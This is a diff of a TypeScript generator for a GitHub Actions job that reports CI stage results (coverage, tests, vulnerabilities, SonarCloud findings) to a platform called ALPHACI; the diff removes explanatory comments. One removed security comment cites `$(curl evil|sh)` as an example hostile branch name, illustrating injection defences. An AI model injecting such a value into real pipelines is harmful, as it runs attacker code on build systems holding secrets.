@@ -7,80 +7,27 @@ import {
   HEAD_SHA_EXPR,
 } from './constants';
 
-/**
- * The job every stage ends with: it reports the stage's results to ALPHACI.
- */
-
-/**
- * Best-effort reporting step that POSTs structured pipeline results to the
- * ALPHACI platform after each stage. Runs with `if: always()` so it fires on
- * success, failure, and cancellation. The curl uses `--max-time 5` and falls
- * back to a warning annotation on any error so the pipeline never fails due to
- * a reporting outage.
- *
- * Security: all GitHub context values (`github.repository`, `github.run_id`,
- * branch names, SHAs) are mapped to shell env vars in the step `env:` block
- * and referenced only as double-quoted shell variables inside the `run:` script.
- * JSON is assembled with `jq --arg` / `--argjson` so hostile branch names
- * (e.g. `$(curl evil|sh)`) cannot escape the string boundary.
- *
- * The quality stage populates `results.coverage` from the upstream test job's
- * `coverage-percent` output and the branch-policy `coverage-threshold` output.
- * Both are passed via env vars and validated as numeric before inclusion so an
- * absent or "unknown" value never corrupts the payload. All other stages send
- * an empty `results: {}`.
- *
- * Stage conclusion is derived from the upstream `needs.*.result` context (not
- * `job.status`, which only reflects this reporting job's own outcome).
- */
 export function reportingJob(
   stage: WorkflowStage,
   needs: string[],
   opts?: {
     testJobId?: string;
     workJobIds?: string[];
-    /**
-     * The browser-suite jobs, whose counts the verify stage reports.
-     *
-     * A list rather than one id because uat and main each have their own job
-     * and only the branch's own runs; the other is skipped and publishes
-     * nothing, so the script takes whichever answered.
-     */
     uiTestJobIds?: string[];
-    /**
-     * A job whose `skip-reason` output explains why the stage's work was left
-     * out on purpose (verify: nothing was deployed). When the work did not run
-     * and this output is non-empty, the stage is reported as skipped with it.
-     */
     skipReasonJobId?: string;
   },
 ) {
-  // Only the chained stages have a context job to read from.
   const chained = stage !== 'access';
   const isQuality = stage === 'quality';
   const testJobId = opts?.testJobId;
   const uiTestJobIds = opts?.uiTestJobIds ?? [];
   const skipReasonJobId = opts?.skipReasonJobId;
 
-  /*
-   * The jobs that ARE the stage, as opposed to the ones that let it start.
-   *
-   * Every stage needs `validate-access`, and in the two later stages it is
-   * plumbing: it re-checks the caller and then hands over to the work. Asking
-   * "did any job succeed?" therefore answered yes as soon as that gate passed,
-   * which is not the same question as "did this stage do anything", and the
-   * gap between the two is what produced 24 package rows reporting a success
-   * with an empty payload. Naming the work explicitly closes it.
-   *
-   * Defaults to `needs` for a stage whose needs ARE its work, which is the
-   * access stage: the gate is the only thing it does.
-   */
   const workJobIds = opts?.workJobIds ?? needs;
   const workRanExpr = workJobIds
     .map((jobId) => `needs.${jobId}.result != 'skipped'`)
     .join(' || ');
 
-  // env vars injected into the step — NO ${{ }} inside the run: script
   const stepEnv: Record<string, string> = {
     ALPHACI_TOKEN: '${{ secrets.ALPHACI_TOKEN }}',
     ALPHACI_REPORT_URL: '${{ secrets.ALPHACI_REPORT_URL }}',
@@ -89,26 +36,9 @@ export function reportingJob(
     GH_SHA: chained ? HEAD_SHA_EXPR : DIRECT_SHA_EXPR,
     GH_RUN_ID: '${{ github.run_id }}',
     GITHUB_TOKEN: '${{ github.token }}',
-    /*
-     * The commit-status context this stage posts under.
-     *
-     * A chained stage runs via `workflow_run`, and GitHub does not attach those
-     * runs to a pull request as checks — so the stage that runs the tests was
-     * invisible to branch protection, which could only require the 5-second
-     * `env-guard`. A commit status is the one verdict from a workflow_run chain
-     * that protection can see, and it lands on the sha `pipeline-context`
-     * resolved, not the branch head GitHub would have guessed.
-     */
     STATUS_CONTEXT: `alphaci/${stage}`,
     STAGE_FAILED: "${{ contains(needs.*.result, 'failure') }}",
     STAGE_CANCELLED: "${{ contains(needs.*.result, 'cancelled') }}",
-    /*
-     * Whether this stage's actual work ran, rather than whether any job did.
-     *
-     * `skipped` is neither failure nor cancelled, so without this a stage whose
-     * work never started fell through to "success" — see the conclusion block
-     * below for what that produced.
-     */
     STAGE_WORK_RAN: `\${{ ${workRanExpr} }}`,
   };
 
@@ -122,61 +52,24 @@ export function reportingJob(
       `\${{ needs.${testJobId}.outputs.coverage-percent }}`;
     stepEnv['COVERAGE_THRESHOLD'] =
       '${{ needs.branch-policy.outputs.coverage-threshold }}';
-    /*
-     * Counts and failing test NAMES, so the product can say
-     * "2 test(s) failed: HealthTests.ReturnsServiceName" instead of handing
-     * over a log and letting someone read it.
-     *
-     * A central workflow that does not publish these outputs yields empty
-     * strings, and the script then omits `tests` entirely. A pipeline pinned
-     * to an older ref therefore reports exactly as it did before, rather
-     * than failing on an output it has never heard of.
-     */
     stepEnv['TESTS_TOTAL'] = `\${{ needs.${testJobId}.outputs.tests-total }}`;
     stepEnv['TESTS_PASSED'] = `\${{ needs.${testJobId}.outputs.tests-passed }}`;
     stepEnv['TESTS_FAILED'] = `\${{ needs.${testJobId}.outputs.tests-failed }}`;
     stepEnv['TESTS_FAILURES'] =
       `\${{ needs.${testJobId}.outputs.tests-failures }}`;
-    /*
-     * Which packages are vulnerable, not just that the audit failed.
-     *
-     * The security job is named 'security' on every stack, which is why one
-     * set of reads serves .NET and Node alike: dotnet-audit.yml and
-     * security-scan.yml both publish these.
-     */
     stepEnv['VULN_CRITICAL'] =
       '${{ needs.security.outputs.vulnerabilities-critical }}';
     stepEnv['VULN_HIGH'] = '${{ needs.security.outputs.vulnerabilities-high }}';
     stepEnv['VULN_ITEMS'] =
       '${{ needs.security.outputs.vulnerabilities-items }}';
-    /*
-     * Findings from the gates whose counts were computed and discarded.
-     *
-     * gitleaks-scan, dotnet-license-scan and dotnet-sbom each publish a count
-     * and nothing read them. It matters most on dev, where these gates are
-     * advisory: the job passes, so its conclusion says nothing, and the count
-     * is the only thing separating 'clean' from '3 secrets found, not blocking
-     * on this branch'.
-     *
-     * Read only when the toolchain actually declares the job. Node fills four
-     * quality slots and has no licence inventory to take; `needs.licenses` there
-     * would name a job that is not in `needs`, which evaluates to empty and
-     * would post a count of nothing as though it were a count of zero.
-     */
     const countOutputs: Record<string, [string, string][]> = {
       secrets: [
         ['SECRETS_FINDINGS', 'findings-count'],
-        // Rule and location. The secret value is absent by construction
-        // upstream — see gitleaks-scan.yml — because a report that carries it
-        // has leaked it into somewhere more people can read than the repo.
         ['SECRETS_ITEMS', 'findings-items'],
       ],
       licenses: [
         ['LICENSE_FORBIDDEN', 'forbidden-count'],
         ['LICENSE_ITEMS', 'forbidden-items'],
-        // Kept apart from the forbidden count on purpose: "this one is
-        // disallowed" and "we could not tell" need different responses, and
-        // merging them either buries a real hit or invents one.
         ['LICENSE_UNKNOWN', 'unknown-count'],
       ],
       sbom: [['SBOM_COMPONENTS', 'component-count']],
@@ -191,52 +84,14 @@ export function reportingJob(
       }
     }
 
-    /*
-     * What SonarCloud actually said, not just whether it passed.
-     *
-     * `sonar` is in the reporting job's `needs` on every stack, so these are
-     * read unconditionally — unlike the counts above, which belong to jobs only
-     * some toolchains declare. A repository without Sonar credentials skips the
-     * job, the outputs arrive empty, and the guards below leave the key out.
-     *
-     * Without these the product could say "sonar failed" and nothing else,
-     * which is an instruction to go and read SonarCloud — the thing this is
-     * supposed to remove.
-     */
     stepEnv['SONAR_GATE'] = '${{ needs.sonar.outputs.gate-status }}';
-    /*
-     * Why the analysis could not run, when the cause is a setting.
-     *
-     * It cannot arrive as an annotation: a workflow-level error is attributed
-     * to `.github`, and those are filtered out because the runner's own
-     * "Process completed with exit code 1" arrives the same way and says
-     * nothing. So the reason travels as an output or not at all.
-     */
     stepEnv['SONAR_BLOCKED_BY'] = '${{ needs.sonar.outputs.blocked-by }}';
     stepEnv['SONAR_CONDITIONS'] =
       '${{ needs.sonar.outputs.failed-conditions }}';
     stepEnv['SONAR_MEASURES'] = '${{ needs.sonar.outputs.measures }}';
-    /*
-     * The most severe issues on new code (rule, file, line, message), so a
-     * developer gets the place to fix and not only a count. Empty from a
-     * central workflow that does not collect them; the guard leaves it out.
-     */
     stepEnv['SONAR_ISSUES'] = '${{ needs.sonar.outputs.issues }}';
   }
 
-  /*
-   * The browser suite's counts and failing test names.
-   *
-   * The verify stage used to publish `results: {}`, so a Playwright run that
-   * executed forty tests and failed three reported one word — and the three
-   * names existed only inside an uploaded artifact nothing reads. These are
-   * the same four outputs a unit-test workflow publishes, so the browser suite
-   * arrives through `results.tests` and renders beside every other tool rather
-   * than needing a surface of its own.
-   *
-   * One set per branch job, because only the branch's own job runs and the
-   * other is skipped; the script below takes whichever answered.
-   */
   uiTestJobIds.forEach((jobId, index) => {
     const slot = String(index);
     stepEnv[`E2E_TOTAL_${slot}`] = `\${{ needs.${jobId}.outputs.tests-total }}`;
@@ -246,20 +101,8 @@ export function reportingJob(
       `\${{ needs.${jobId}.outputs.tests-failed }}`;
     stepEnv[`E2E_FAILURES_${slot}`] =
       `\${{ needs.${jobId}.outputs.tests-failures }}`;
-    /*
-     * The names of the tests that PASSED, as a one-line JSON array. Passed
-     * through env like the other outputs and never interpolated into the
-     * script body, so a long list cannot push the generated run block towards
-     * GitHub's 21,000-character expression limit: the expression is this one
-     * short reference, and the value is read as a shell variable.
-     */
     stepEnv[`E2E_PASSES_${slot}`] =
       `\${{ needs.${jobId}.outputs.tests-passes }}`;
-    /*
-     * Every test with what it checks, its steps and its full error, as a
-     * one-line JSON array (failures first, capped by the central workflow).
-     * By reference through env for the same 21,000-character reason.
-     */
     stepEnv[`E2E_CASES_${slot}`] = `\${{ needs.${jobId}.outputs.tests-cases }}`;
   });
 
@@ -622,33 +465,9 @@ export function reportingJob(
   ];
 
   return {
-    // `always()` would otherwise run it, with ALPHACI_TOKEN, after a fork's
-    // run skipped the whole stage (see CHAIN_RUN_ALLOWED).
     if: `\${{ always() && (${CHAIN_RUN_ALLOWED}) }}`,
     needs,
     runs_on: 'ubuntu-latest',
-    /*
-     * Granted on this job alone, so reading run metadata cannot widen what the
-     * build and deploy jobs are allowed to do.
-     *
-     * `actions: read` is what makes failure capture work AT ALL on a private
-     * repository. Declaring `permissions:` sets every unlisted scope to none,
-     * and the jobs API needs `actions: read` unless the repository is public,
-     * where the same data is readable without it. That is exactly why the
-     * failed job name was recorded for every public test repo and for none of
-     * the private ones: the call 401'd and `|| true` swallowed it. Private is
-     * the default for real customers, so the product was blind precisely where
-     * it mattered.
-     *
-     * `checks: read` is for the annotations, which carry the file, line and
-     * message of each individual error.
-     *
-     * `statuses: write` is what lets this job put the stage's verdict on the
-     * commit. A chained stage runs via `workflow_run` and never appears as a
-     * pull-request check, so without this the only thing branch protection
-     * could require was a five-second environment check - and a pull request
-     * into uat could be merged with every test failing.
-     */
     permissions: {
       contents: 'read',
       actions: 'read',
